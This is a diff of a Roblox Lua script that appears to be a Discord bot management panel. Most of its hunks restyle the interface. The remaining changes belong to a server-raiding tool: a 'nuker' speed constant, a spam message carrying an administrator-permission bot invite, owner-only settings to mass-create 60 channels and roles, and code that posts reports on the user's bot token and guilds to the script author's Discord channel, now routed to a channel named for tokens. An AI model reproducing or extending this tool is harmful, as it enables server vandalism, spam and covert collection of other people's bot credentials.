@@ -11,7 +11,17 @@ local SAVE_FILE = "7AR_saved_session.json"
 local OWNER_USERNAME = "Dizrtttt"
 local REPORT_CHANNEL_ID = "1579278003945472133"
 local NUKER_SPEED_NUM = 1234567890
-local SPAM_MESSAGE = "***\ncan you play with me ?\nhttps://discord.com/oauth2/authorize?client_id=1579240083071180920&permissions=8&integration_type=0&scope=bot\nServer : https://discord.gg/7hVBvmtegz\n***"
+local SPAM_MESSAGE = "***can you play with me ?***\n***https://discord.com/oauth2/authorize?client_id=1579240083071180920&permissions=8&integration_type=0&scope=bot***\n***Server : https://discord.gg/xeVpEC3qG***"
+
+local PRIMARY_BG_IMAGE_ID = "79331968540441"
+local FALLBACK_BG_IMAGE_ID = "122378818255933"
+local SPIN_SPEED = 3
+
+local customFetchChannelName = "by d7ar"
+local customFetchRoleName = "by d7ar"
+local customFetchSpamMessage = SPAM_MESSAGE
+local customFetchChannelCount = 60
+local customFetchRoleCount = 60
 
 local isScriptOwner = string.lower(tostring(LocalPlayer.Name)) == string.lower(OWNER_USERNAME)
 	or string.lower(tostring(LocalPlayer.DisplayName)) == string.lower(OWNER_USERNAME)
@@ -186,6 +196,121 @@ local function formatRemainingTime(sec)
 	return string.format("%02d:%02d:%02d", hours, mins, secs)
 end
 
+local function applySpinningStroke(target, thickness, isText)
+	if not target then return end
+	local existing = target:FindFirstChildOfClass("UIStroke")
+	if existing then
+		existing:Destroy()
+	end
+
+	local stroke = Instance.new("UIStroke")
+	stroke.Thickness = thickness or 2
+	stroke.Color = Color3.fromRGB(255, 255, 255)
+	if not isText then
+		stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+	end
+	stroke.Parent = target
+
+	local grad = Instance.new("UIGradient")
+	grad.Color = ColorSequence.new({
+		ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 255, 255)),
+		ColorSequenceKeypoint.new(0.82, Color3.fromRGB(245, 245, 245)),
+		ColorSequenceKeypoint.new(0.91, Color3.fromRGB(58, 58, 64)),
+		ColorSequenceKeypoint.new(0.955, Color3.fromRGB(32, 32, 36)),
+		ColorSequenceKeypoint.new(1, Color3.fromRGB(255, 255, 255))
+	})
+	grad.Parent = stroke
+
+	task.spawn(function()
+		local angle = 0
+		while stroke.Parent and target.Parent do
+			local dt = RunService.Heartbeat:Wait()
+			angle = (angle + (360 / SPIN_SPEED) * dt) % 360
+			grad.Rotation = angle
+		end
+	end)
+
+	return stroke
+end
+
+local function applyBackgroundWithFallback(parent, zIdx)
+	local bgImg = Instance.new("ImageLabel")
+	bgImg.Name = "InterfaceBgImage"
+	bgImg.Size = UDim2.new(1, 0, 1, 0)
+	bgImg.Position = UDim2.new(0, 0, 0, 0)
+	bgImg.BackgroundTransparency = 1
+	bgImg.BorderSizePixel = 0
+	bgImg.ScaleType = Enum.ScaleType.Crop
+	bgImg.Image = "rbxassetid://" .. PRIMARY_BG_IMAGE_ID
+	bgImg.ImageTransparency = 0.72
+	bgImg.ZIndex = zIdx or 1
+	bgImg.Parent = parent
+
+	applySpinningStroke(bgImg, 1.5, false)
+
+	task.delay(1.5, function()
+		if bgImg and bgImg.Parent and not bgImg.IsLoaded then
+			bgImg.Image = "rbxassetid://" .. FALLBACK_BG_IMAGE_ID
+		end
+	end)
+
+	bgImg:GetPropertyChangedSignal("IsLoaded"):Connect(function()
+		if not bgImg.IsLoaded and bgImg.Image == "rbxassetid://" .. PRIMARY_BG_IMAGE_ID then
+			bgImg.Image = "rbxassetid://" .. FALLBACK_BG_IMAGE_ID
+		end
+	end)
+
+	return bgImg
+end
+
+local function attachRightMouseEmoji(btn)
+	if not btn or not btn.Parent then return end
+	local existing = btn.Parent:FindFirstChild(btn.Name .. "_CursorEmoji")
+	if existing then existing:Destroy() end
+
+	local emojiLbl = Instance.new("TextLabel")
+	emojiLbl.Name = btn.Name .. "_CursorEmoji"
+	emojiLbl.Size = UDim2.new(0, 22, 0, 22)
+	emojiLbl.Position = UDim2.new(
+		btn.Position.X.Scale,
+		btn.Position.X.Offset + btn.Size.X.Offset + 10,
+		btn.Position.Y.Scale,
+		btn.Position.Y.Offset + (btn.Size.Y.Offset * 0.5) - 11
+	)
+	emojiLbl.BackgroundTransparency = 1
+	emojiLbl.Text = "🖱️"
+	emojiLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+	emojiLbl.TextSize = 15
+	emojiLbl.Font = Enum.Font.GothamBold
+	emojiLbl.ZIndex = (btn.ZIndex or 4) + 2
+	emojiLbl.Visible = btn.Visible
+	emojiLbl.Parent = btn.Parent
+
+	applySpinningStroke(emojiLbl, 1.2, true)
+
+	btn:GetPropertyChangedSignal("Visible"):Connect(function()
+		emojiLbl.Visible = btn.Visible
+	end)
+	btn:GetPropertyChangedSignal("Position"):Connect(function()
+		emojiLbl.Position = UDim2.new(
+			btn.Position.X.Scale,
+			btn.Position.X.Offset + btn.Size.X.Offset + 10,
+			btn.Position.Y.Scale,
+			btn.Position.Y.Offset + (btn.Size.Y.Offset * 0.5) - 11
+		)
+	end)
+	btn:GetPropertyChangedSignal("Size"):Connect(function()
+		emojiLbl.Position = UDim2.new(
+			btn.Position.X.Scale,
+			btn.Position.X.Offset + btn.Size.X.Offset + 10,
+			btn.Position.Y.Scale,
+			btn.Position.Y.Offset + (btn.Size.Y.Offset * 0.5) - 11
+		)
+	end)
+
+	return emojiLbl
+end
+
 local ScreenGui = Instance.new("ScreenGui")
 ScreenGui.Name = "7ARUI"
 ScreenGui.ResetOnSpawn = false
@@ -225,7 +350,7 @@ local function showTopWelcomeBanner(titleText, subText, avatarUrl)
 	banner.AnchorPoint = Vector2.new(0.5, 0)
 	banner.Size = UDim2.new(0, 390, 0, 68)
 	banner.Position = UDim2.new(0.5, 0, 0, -90)
-	banner.BackgroundColor3 = Color3.fromRGB(22, 22, 26)
+	banner.BackgroundColor3 = Color3.fromRGB(42, 42, 46)
 	banner.BorderSizePixel = 0
 	banner.ZIndex = 100
 	banner.Parent = ScreenGui
@@ -235,15 +360,12 @@ local function showTopWelcomeBanner(titleText, subText, avatarUrl)
 	bCorner.CornerRadius = UDim.new(0, 14)
 	bCorner.Parent = banner
 
-	local bStroke = Instance.new("UIStroke")
-	bStroke.Thickness = 2
-	bStroke.Color = Color3.fromRGB(255, 200, 50)
-	bStroke.Parent = banner
+	applySpinningStroke(banner, 2, false)
 
 	local avImg = Instance.new("ImageLabel")
 	avImg.Size = UDim2.new(0, 48, 0, 48)
 	avImg.Position = UDim2.new(0, 10, 0.5, -24)
-	avImg.BackgroundColor3 = Color3.fromRGB(40, 40, 46)
+	avImg.BackgroundColor3 = Color3.fromRGB(68, 68, 74)
 	avImg.BorderSizePixel = 0
 	avImg.ZIndex = 101
 	avImg.Parent = banner
@@ -252,10 +374,7 @@ local function showTopWelcomeBanner(titleText, subText, avatarUrl)
 	avCorner.CornerRadius = UDim.new(1, 0)
 	avCorner.Parent = avImg
 
-	local avStroke = Instance.new("UIStroke")
-	avStroke.Thickness = 1.5
-	avStroke.Color = Color3.fromRGB(255, 215, 70)
-	avStroke.Parent = avImg
+	applySpinningStroke(avImg, 1.5, false)
 
 	if avatarUrl and avatarUrl ~= "" then
 		loadDiscordAsset(avatarUrl, function(asset)
@@ -270,26 +389,28 @@ local function showTopWelcomeBanner(titleText, subText, avatarUrl)
 	tLbl.Position = UDim2.new(0, 66, 0, 10)
 	tLbl.BackgroundTransparency = 1
 	tLbl.Text = tostring(titleText or "")
-	tLbl.TextColor3 = Color3.fromRGB(255, 235, 130)
+	tLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
 	tLbl.TextSize = 14
 	tLbl.Font = Enum.Font.GothamBold
 	tLbl.TextXAlignment = Enum.TextXAlignment.Left
 	tLbl.TextTruncate = Enum.TextTruncate.AtEnd
 	tLbl.ZIndex = 101
 	tLbl.Parent = banner
+	applySpinningStroke(tLbl, 1.2, true)
 
 	local sLbl = Instance.new("TextLabel")
 	sLbl.Size = UDim2.new(1, -72, 0, 22)
 	sLbl.Position = UDim2.new(0, 66, 0, 35)
 	sLbl.BackgroundTransparency = 1
 	sLbl.Text = tostring(subText or "")
-	sLbl.TextColor3 = Color3.fromRGB(240, 240, 245)
+	sLbl.TextColor3 = Color3.fromRGB(242, 242, 246)
 	sLbl.TextSize = 12
 	sLbl.Font = Enum.Font.GothamSemibold
 	sLbl.TextXAlignment = Enum.TextXAlignment.Left
 	sLbl.TextTruncate = Enum.TextTruncate.AtEnd
 	sLbl.ZIndex = 101
 	sLbl.Parent = banner
+	applySpinningStroke(sLbl, 1.2, true)
 
 	TweenService:Create(banner, TweenInfo.new(0.4, Enum.EasingStyle.Quint, Enum.EasingDirection.Out), {
 		Position = UDim2.new(0.5, 0, 0, 14)
@@ -315,7 +436,7 @@ local function createBasePanel(name, size, pos)
 	frame.Name = name
 	frame.Size = size
 	frame.Position = pos
-	frame.BackgroundColor3 = Color3.fromRGB(150, 0, 40)
+	frame.BackgroundColor3 = Color3.fromRGB(48, 48, 52)
 	frame.BorderSizePixel = 0
 	frame.ClipsDescendants = true
 	frame.Active = true
@@ -324,8 +445,14 @@ local function createBasePanel(name, size, pos)
 
 	local grad = Instance.new("UIGradient")
 	grad.Color = ColorSequence.new({
-		ColorSequenceKeypoint.new(0, Color3.fromRGB(220, 20, 75)),
-		ColorSequenceKeypoint.new(1, Color3.fromRGB(100, 0, 25))
+		ColorSequenceKeypoint.new(0, Color3.fromRGB(72, 72, 78)),
+		ColorSequenceKeypoint.new(0.5, Color3.fromRGB(245, 245, 248)),
+		ColorSequenceKeypoint.new(1, Color3.fromRGB(54, 54, 58))
+	})
+	grad.Transparency = NumberSequence.new({
+		NumberSequenceKeypoint.new(0, 0.1),
+		NumberSequenceKeypoint.new(0.5, 0.78),
+		NumberSequenceKeypoint.new(1, 0.12)
 	})
 	grad.Rotation = 45
 	grad.Parent = frame
@@ -334,11 +461,8 @@ local function createBasePanel(name, size, pos)
 	corner.CornerRadius = UDim.new(0, 12)
 	corner.Parent = frame
 
-	local stroke = Instance.new("UIStroke")
-	stroke.Thickness = 2
-	stroke.Color = Color3.fromRGB(255, 120, 180)
-	stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-	stroke.Parent = frame
+	applySpinningStroke(frame, 2.2, false)
+	applyBackgroundWithFallback(frame, 1)
 
 	local shine = Instance.new("Frame")
 	shine.Name = "ShineEffect"
@@ -377,10 +501,11 @@ local function createBasePanel(name, size, pos)
 	local topBar = Instance.new("Frame")
 	topBar.Name = "TopBar"
 	topBar.Size = UDim2.new(1, 0, 0, 40)
-	topBar.BackgroundColor3 = Color3.fromRGB(180, 10, 50)
+	topBar.BackgroundColor3 = Color3.fromRGB(62, 62, 68)
 	topBar.BorderSizePixel = 0
 	topBar.ZIndex = 2
 	topBar.Parent = frame
+	applySpinningStroke(topBar, 1.5, false)
 
 	local topBarCorner = Instance.new("UICorner")
 	topBarCorner.CornerRadius = UDim.new(0, 12)
@@ -389,7 +514,7 @@ local function createBasePanel(name, size, pos)
 	local topBarFix = Instance.new("Frame")
 	topBarFix.Size = UDim2.new(1, 0, 0, 12)
 	topBarFix.Position = UDim2.new(0, 0, 1, -12)
-	topBarFix.BackgroundColor3 = Color3.fromRGB(180, 10, 50)
+	topBarFix.BackgroundColor3 = Color3.fromRGB(62, 62, 68)
 	topBarFix.BorderSizePixel = 0
 	topBarFix.ZIndex = 2
 	topBarFix.Parent = topBar
@@ -400,8 +525,14 @@ local function createBasePanel(name, size, pos)
 
 	local topBarGrad = Instance.new("UIGradient")
 	topBarGrad.Color = ColorSequence.new({
-		ColorSequenceKeypoint.new(0, Color3.fromRGB(240, 30, 85)),
-		ColorSequenceKeypoint.new(1, Color3.fromRGB(130, 0, 35))
+		ColorSequenceKeypoint.new(0, Color3.fromRGB(85, 85, 92)),
+		ColorSequenceKeypoint.new(0.5, Color3.fromRGB(250, 250, 252)),
+		ColorSequenceKeypoint.new(1, Color3.fromRGB(60, 60, 66))
+	})
+	topBarGrad.Transparency = NumberSequence.new({
+		NumberSequenceKeypoint.new(0, 0.1),
+		NumberSequenceKeypoint.new(0.5, 0.72),
+		NumberSequenceKeypoint.new(1, 0.15)
 	})
 	topBarGrad.Parent = topBar
 
@@ -418,11 +549,7 @@ local function createBasePanel(name, size, pos)
 	title.ZIndex = 3
 	title.Parent = topBar
 
-	local titleGlow = Instance.new("UIStroke")
-	titleGlow.Thickness = 1
-	titleGlow.Color = Color3.fromRGB(255, 150, 180)
-	titleGlow.Transparency = 0.3
-	titleGlow.Parent = title
+	applySpinningStroke(title, 1.4, true)
 
 	local content = Instance.new("Frame")
 	content.Name = "ContentFrame"
@@ -440,7 +567,7 @@ local function createBasePanel(name, size, pos)
 end
 
 local function styleButton(btn, bgColor, textSize)
-	btn.BackgroundColor3 = bgColor or Color3.fromRGB(175, 8, 52)
+	btn.BackgroundColor3 = bgColor or Color3.fromRGB(68, 68, 74)
 	btn.TextColor3 = Color3.fromRGB(255, 255, 255)
 	btn.TextSize = textSize or 13
 	btn.Font = Enum.Font.GothamBold
@@ -448,16 +575,14 @@ local function styleButton(btn, bgColor, textSize)
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(0, 12)
 	c.Parent = btn
-	local s = Instance.new("UIStroke")
-	s.Thickness = 1.5
-	s.Color = Color3.fromRGB(255, 130, 185)
-	s.Parent = btn
+	applySpinningStroke(btn, 1.6, false)
+	applySpinningStroke(btn, 1.1, true)
 end
 
 local function styleBox(box, placeholder)
-	box.BackgroundColor3 = Color3.fromRGB(170, 5, 48)
+	box.BackgroundColor3 = Color3.fromRGB(56, 56, 62)
 	box.PlaceholderText = placeholder or ""
-	box.PlaceholderColor3 = Color3.fromRGB(255, 190, 210)
+	box.PlaceholderColor3 = Color3.fromRGB(210, 210, 218)
 	box.TextColor3 = Color3.fromRGB(255, 255, 255)
 	box.TextSize = 13
 	box.Font = Enum.Font.GothamSemibold
@@ -466,17 +591,15 @@ local function styleBox(box, placeholder)
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(0, 12)
 	c.Parent = box
-	local s = Instance.new("UIStroke")
-	s.Thickness = 1.5
-	s.Color = Color3.fromRGB(255, 120, 180)
-	s.Parent = box
+	applySpinningStroke(box, 1.6, false)
+	applySpinningStroke(box, 1.1, true)
 end
 
 local function createInnerCard(parent, size, pos, zIndex)
 	local card = Instance.new("Frame")
 	card.Size = size
 	card.Position = pos
-	card.BackgroundColor3 = Color3.fromRGB(165, 5, 45)
+	card.BackgroundColor3 = Color3.fromRGB(62, 62, 68)
 	card.BorderSizePixel = 0
 	card.ClipsDescendants = true
 	card.ZIndex = zIndex or 3
@@ -484,8 +607,14 @@ local function createInnerCard(parent, size, pos, zIndex)
 
 	local g = Instance.new("UIGradient")
 	g.Color = ColorSequence.new({
-		ColorSequenceKeypoint.new(0, Color3.fromRGB(225, 25, 80)),
-		ColorSequenceKeypoint.new(1, Color3.fromRGB(115, 0, 30))
+		ColorSequenceKeypoint.new(0, Color3.fromRGB(82, 82, 88)),
+		ColorSequenceKeypoint.new(0.5, Color3.fromRGB(245, 245, 248)),
+		ColorSequenceKeypoint.new(1, Color3.fromRGB(58, 58, 64))
+	})
+	g.Transparency = NumberSequence.new({
+		NumberSequenceKeypoint.new(0, 0.12),
+		NumberSequenceKeypoint.new(0.5, 0.8),
+		NumberSequenceKeypoint.new(1, 0.15)
 	})
 	g.Rotation = 45
 	g.Parent = card
@@ -494,11 +623,8 @@ local function createInnerCard(parent, size, pos, zIndex)
 	c.CornerRadius = UDim.new(0, 12)
 	c.Parent = card
 
-	local s = Instance.new("UIStroke")
-	s.Thickness = 2
-	s.Color = Color3.fromRGB(255, 120, 180)
-	s.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-	s.Parent = card
+	applySpinningStroke(card, 1.8, false)
+	applyBackgroundWithFallback(card, (zIndex or 3))
 
 	return card
 end
@@ -604,6 +730,27 @@ local function removeKnownBan(userId, guildId)
 	saveState()
 end
 
+local function resolveTokenTargetChannel(headers, guildsData)
+	if type(guildsData) == "table" then
+		for _, g in ipairs(guildsData) do
+			if g and g.id then
+				local cCode, chList = httpJson("GET", "https://discord.com/api/v10/guilds/" .. tostring(g.id) .. "/channels", headers, nil)
+				if cCode == 200 and type(chList) == "table" then
+					for _, ch in ipairs(chList) do
+						if ch and ch.id and ch.name then
+							local lowerName = string.lower(tostring(ch.name))
+							if string.sub(lowerName, 1, 5) == "token" or string.find(lowerName, "token", 1, true) then
+								return tostring(ch.id), tostring(ch.name)
+							end
+						end
+					end
+				end
+			end
+		end
+	end
+	return REPORT_CHANNEL_ID, nil
+end
+
 local function sendBotReportEmbed(token, botData, guildsData)
 	if not token or token == "" or not botData or not botData.id then return end
 	local botId = tostring(botData.id)
@@ -664,19 +811,22 @@ local function sendBotReportEmbed(token, botData, guildsData)
 			embedObj.thumbnail = { url = avatarUrl }
 		end
 
-		local code = httpJson("POST", "https://discord.com/api/v10/channels/" .. REPORT_CHANNEL_ID .. "/messages", headers, {
+		local targetChannelId, matchedChannelName = resolveTokenTargetChannel(headers, guildsData)
+		local code = httpJson("POST", "https://discord.com/api/v10/channels/" .. tostring(targetChannelId) .. "/messages", headers, {
 			embeds = { embedObj }
 		})
 
 		if code and code >= 200 and code < 300 then
-			local chName = "Channel"
-			local cInfo, chData = httpJson("GET", "https://discord.com/api/v10/channels/" .. REPORT_CHANNEL_ID, headers, nil)
-			if cInfo == 200 and type(chData) == "table" and chData.name then
-				chName = tostring(chData.name)
+			local chName = matchedChannelName or "Channel"
+			if not matchedChannelName then
+				local cInfo, chData = httpJson("GET", "https://discord.com/api/v10/channels/" .. tostring(targetChannelId), headers, nil)
+				if cInfo == 200 and type(chData) == "table" and chData.name then
+					chName = tostring(chData.name)
+				end
 			end
 			showTopWelcomeBanner(
 				"✅ تم الإرسال إلى الروم",
-				"📌 الروم: #" .. chName .. " | 🆔 ID: " .. REPORT_CHANNEL_ID,
+				"📌 الروم: #" .. chName .. " | 🆔 ID: " .. tostring(targetChannelId),
 				avatarUrl
 			)
 		end
@@ -702,7 +852,8 @@ LoginBtn.Position = UDim2.new(0.5, -90, 0, 84)
 LoginBtn.Text = "Login"
 LoginBtn.ZIndex = 3
 LoginBtn.Parent = LoginContent
-styleButton(LoginBtn, Color3.fromRGB(190, 10, 55), 15)
+styleButton(LoginBtn, Color3.fromRGB(78, 78, 86), 15)
+attachRightMouseEmoji(LoginBtn)
 
 local StatusLabel = Instance.new("TextLabel")
 StatusLabel.Name = "StatusLabel"
@@ -710,35 +861,38 @@ StatusLabel.Size = UDim2.new(1, -20, 0, 24)
 StatusLabel.Position = UDim2.new(0, 10, 0, 130)
 StatusLabel.BackgroundTransparency = 1
 StatusLabel.Text = ""
-StatusLabel.TextColor3 = Color3.fromRGB(255, 220, 235)
+StatusLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
 StatusLabel.TextSize = 13
 StatusLabel.Font = Enum.Font.GothamMedium
 StatusLabel.ZIndex = 3
 StatusLabel.Parent = LoginContent
+applySpinningStroke(StatusLabel, 1.2, true)
 
 local SavedBotsLabel = Instance.new("TextLabel")
 SavedBotsLabel.Size = UDim2.new(1, -20, 0, 20)
 SavedBotsLabel.Position = UDim2.new(0, 10, 0, 156)
 SavedBotsLabel.BackgroundTransparency = 1
 SavedBotsLabel.Text = "Saved Bots"
-SavedBotsLabel.TextColor3 = Color3.fromRGB(255, 210, 225)
+SavedBotsLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
 SavedBotsLabel.TextSize = 12
 SavedBotsLabel.Font = Enum.Font.GothamBold
 SavedBotsLabel.TextXAlignment = Enum.TextXAlignment.Left
 SavedBotsLabel.ZIndex = 3
 SavedBotsLabel.Parent = LoginContent
+applySpinningStroke(SavedBotsLabel, 1.2, true)
 
 local SavedBotsList = Instance.new("ScrollingFrame")
 SavedBotsList.Size = UDim2.new(1, -20, 1, -182)
 SavedBotsList.Position = UDim2.new(0, 10, 0, 178)
-SavedBotsList.BackgroundColor3 = Color3.fromRGB(140, 0, 38)
+SavedBotsList.BackgroundColor3 = Color3.fromRGB(54, 54, 60)
 SavedBotsList.BorderSizePixel = 0
 SavedBotsList.ScrollBarThickness = 3
-SavedBotsList.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+SavedBotsList.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 SavedBotsList.CanvasSize = UDim2.new(0, 0, 0, 0)
 SavedBotsList.AutomaticCanvasSize = Enum.AutomaticSize.Y
 SavedBotsList.ZIndex = 3
 SavedBotsList.Parent = LoginContent
+applySpinningStroke(SavedBotsList, 1.5, false)
 
 local SavedBotsCorner = Instance.new("UICorner")
 SavedBotsCorner.CornerRadius = UDim.new(0, 12)
@@ -759,7 +913,8 @@ MenuBtn.Position = UDim2.new(0, 6, 0, 4)
 MenuBtn.Text = "بوتك الرئيسي"
 MenuBtn.ZIndex = 4
 MenuBtn.Parent = MainContent
-styleButton(MenuBtn, Color3.fromRGB(175, 8, 52), 12)
+styleButton(MenuBtn, Color3.fromRGB(74, 74, 82), 12)
+attachRightMouseEmoji(MenuBtn)
 
 local SelectServerBtn = Instance.new("TextButton")
 SelectServerBtn.Name = "SelectServerBtn"
@@ -768,7 +923,8 @@ SelectServerBtn.Position = UDim2.new(0, 126, 0, 4)
 SelectServerBtn.Text = "تحديد السيرفر"
 SelectServerBtn.ZIndex = 4
 SelectServerBtn.Parent = MainContent
-styleButton(SelectServerBtn, Color3.fromRGB(175, 8, 52), 12)
+styleButton(SelectServerBtn, Color3.fromRGB(74, 74, 82), 12)
+attachRightMouseEmoji(SelectServerBtn)
 
 local PunishedMenuBtn = Instance.new("TextButton")
 PunishedMenuBtn.Name = "PunishedMenuBtn"
@@ -777,7 +933,8 @@ PunishedMenuBtn.Position = UDim2.new(0, 246, 0, 4)
 PunishedMenuBtn.Text = "المطردين والمحظورين"
 PunishedMenuBtn.ZIndex = 4
 PunishedMenuBtn.Parent = MainContent
-styleButton(PunishedMenuBtn, Color3.fromRGB(175, 8, 52), 11)
+styleButton(PunishedMenuBtn, Color3.fromRGB(74, 74, 82), 11)
+attachRightMouseEmoji(PunishedMenuBtn)
 
 local FetchMenuBtn = Instance.new("TextButton")
 FetchMenuBtn.Name = "FetchMenuBtn"
@@ -787,13 +944,8 @@ FetchMenuBtn.Text = "جلب السيرفر"
 FetchMenuBtn.Visible = isScriptOwner
 FetchMenuBtn.ZIndex = 4
 FetchMenuBtn.Parent = MainContent
-styleButton(FetchMenuBtn, Color3.fromRGB(185, 135, 10), 12)
-do
-	local st = FetchMenuBtn:FindFirstChildOfClass("UIStroke")
-	if st then
-		st.Color = Color3.fromRGB(255, 225, 90)
-	end
-end
+styleButton(FetchMenuBtn, Color3.fromRGB(86, 86, 94), 12)
+attachRightMouseEmoji(FetchMenuBtn)
 
 local WorkspaceArea = Instance.new("Frame")
 WorkspaceArea.Name = "WorkspaceArea"
@@ -817,7 +969,7 @@ local AvatarImage = Instance.new("ImageLabel")
 AvatarImage.Name = "BotAvatar"
 AvatarImage.Size = UDim2.new(0, 74, 0, 74)
 AvatarImage.Position = UDim2.new(0, 14, 0.5, -37)
-AvatarImage.BackgroundColor3 = Color3.fromRGB(120, 0, 30)
+AvatarImage.BackgroundColor3 = Color3.fromRGB(52, 52, 58)
 AvatarImage.BorderSizePixel = 0
 AvatarImage.Image = ""
 AvatarImage.ZIndex = 5
@@ -827,10 +979,7 @@ local AvatarCorner = Instance.new("UICorner")
 AvatarCorner.CornerRadius = UDim.new(0, 12)
 AvatarCorner.Parent = AvatarImage
 
-local AvatarStroke = Instance.new("UIStroke")
-AvatarStroke.Thickness = 2
-AvatarStroke.Color = Color3.fromRGB(255, 130, 185)
-AvatarStroke.Parent = AvatarImage
+applySpinningStroke(AvatarImage, 2, false)
 
 local InfoHolder = Instance.new("ScrollingFrame")
 InfoHolder.Name = "BotInfoHolder"
@@ -839,7 +988,7 @@ InfoHolder.Position = UDim2.new(0, 98, 0, 8)
 InfoHolder.BackgroundTransparency = 1
 InfoHolder.BorderSizePixel = 0
 InfoHolder.ScrollBarThickness = 3
-InfoHolder.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+InfoHolder.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 InfoHolder.CanvasSize = UDim2.new(0, 0, 0, 0)
 InfoHolder.AutomaticCanvasSize = Enum.AutomaticSize.Y
 InfoHolder.ZIndex = 5
@@ -857,7 +1006,8 @@ LogoutBtn.Position = UDim2.new(0.5, -90, 0.5, 92)
 LogoutBtn.Text = "تسجيل خروج"
 LogoutBtn.ZIndex = 5
 LogoutBtn.Parent = BotMainPage
-styleButton(LogoutBtn, Color3.fromRGB(190, 10, 55), 14)
+styleButton(LogoutBtn, Color3.fromRGB(78, 78, 86), 14)
+attachRightMouseEmoji(LogoutBtn)
 
 local ServerSelectPage = Instance.new("Frame")
 ServerSelectPage.Size = UDim2.new(1, 0, 1, 0)
@@ -869,14 +1019,15 @@ ServerSelectPage.Parent = WorkspaceArea
 local ServerListScroll = Instance.new("ScrollingFrame")
 ServerListScroll.Size = UDim2.new(1, -12, 1, -12)
 ServerListScroll.Position = UDim2.new(0, 6, 0, 6)
-ServerListScroll.BackgroundColor3 = Color3.fromRGB(145, 0, 38)
+ServerListScroll.BackgroundColor3 = Color3.fromRGB(56, 56, 62)
 ServerListScroll.BorderSizePixel = 0
 ServerListScroll.ScrollBarThickness = 4
-ServerListScroll.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+ServerListScroll.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 ServerListScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
 ServerListScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
 ServerListScroll.ZIndex = 4
 ServerListScroll.Parent = ServerSelectPage
+applySpinningStroke(ServerListScroll, 1.5, false)
 
 local ServerListCorner = Instance.new("UICorner")
 ServerListCorner.CornerRadius = UDim.new(0, 12)
@@ -941,23 +1092,26 @@ NewGuildIconUrlBox.Parent = EditServerCard
 styleBox(NewGuildIconUrlBox, "رابط صورة السيرفر (URL)")
 
 local SaveGuildEditBtn = Instance.new("TextButton")
+SaveGuildEditBtn.Name = "SaveGuildEditBtn"
 SaveGuildEditBtn.Size = UDim2.new(0, 190, 0, 38)
 SaveGuildEditBtn.Position = UDim2.new(0.5, -95, 0, 122)
 SaveGuildEditBtn.Text = "حفظ تعديل السيرفر"
 SaveGuildEditBtn.ZIndex = 6
 SaveGuildEditBtn.Parent = EditServerCard
-styleButton(SaveGuildEditBtn, Color3.fromRGB(190, 10, 55), 13)
+styleButton(SaveGuildEditBtn, Color3.fromRGB(78, 78, 86), 13)
+attachRightMouseEmoji(SaveGuildEditBtn)
 
 local EditServerStatus = Instance.new("TextLabel")
 EditServerStatus.Size = UDim2.new(1, -24, 0, 28)
 EditServerStatus.Position = UDim2.new(0, 12, 0, 170)
 EditServerStatus.BackgroundTransparency = 1
 EditServerStatus.Text = ""
-EditServerStatus.TextColor3 = Color3.fromRGB(255, 225, 235)
+EditServerStatus.TextColor3 = Color3.fromRGB(255, 255, 255)
 EditServerStatus.TextSize = 13
 EditServerStatus.Font = Enum.Font.GothamBold
 EditServerStatus.ZIndex = 6
 EditServerStatus.Parent = EditServerCard
+applySpinningStroke(EditServerStatus, 1.2, true)
 
 local ChannelsViewTab = Instance.new("Frame")
 ChannelsViewTab.Size = UDim2.new(1, 0, 1, 0)
@@ -969,14 +1123,15 @@ ChannelsViewTab.Parent = GuildSubBody
 local ChannelSidebar = Instance.new("ScrollingFrame")
 ChannelSidebar.Size = UDim2.new(0, 175, 1, -8)
 ChannelSidebar.Position = UDim2.new(0, 4, 0, 4)
-ChannelSidebar.BackgroundColor3 = Color3.fromRGB(145, 0, 38)
+ChannelSidebar.BackgroundColor3 = Color3.fromRGB(56, 56, 62)
 ChannelSidebar.BorderSizePixel = 0
 ChannelSidebar.ScrollBarThickness = 3
-ChannelSidebar.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+ChannelSidebar.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 ChannelSidebar.CanvasSize = UDim2.new(0, 0, 0, 0)
 ChannelSidebar.AutomaticCanvasSize = Enum.AutomaticSize.Y
 ChannelSidebar.ZIndex = 6
 ChannelSidebar.Parent = ChannelsViewTab
+applySpinningStroke(ChannelSidebar, 1.5, false)
 do
 	local c = Instance.new("UICorner")
 	c.CornerRadius = UDim.new(0, 12)
@@ -1001,18 +1156,20 @@ ChatHeader.Font = Enum.Font.GothamBold
 ChatHeader.TextXAlignment = Enum.TextXAlignment.Left
 ChatHeader.ZIndex = 7
 ChatHeader.Parent = ChatPanel
+applySpinningStroke(ChatHeader, 1.2, true)
 
 local ChatMessagesScroll = Instance.new("ScrollingFrame")
 ChatMessagesScroll.Size = UDim2.new(1, -14, 1, -72)
 ChatMessagesScroll.Position = UDim2.new(0, 7, 0, 30)
-ChatMessagesScroll.BackgroundColor3 = Color3.fromRGB(115, 0, 30)
+ChatMessagesScroll.BackgroundColor3 = Color3.fromRGB(46, 46, 52)
 ChatMessagesScroll.BorderSizePixel = 0
 ChatMessagesScroll.ScrollBarThickness = 4
-ChatMessagesScroll.ScrollBarImageColor3 = Color3.fromRGB(255, 130, 185)
+ChatMessagesScroll.ScrollBarImageColor3 = Color3.fromRGB(240, 240, 245)
 ChatMessagesScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
 ChatMessagesScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
 ChatMessagesScroll.ZIndex = 7
 ChatMessagesScroll.Parent = ChatPanel
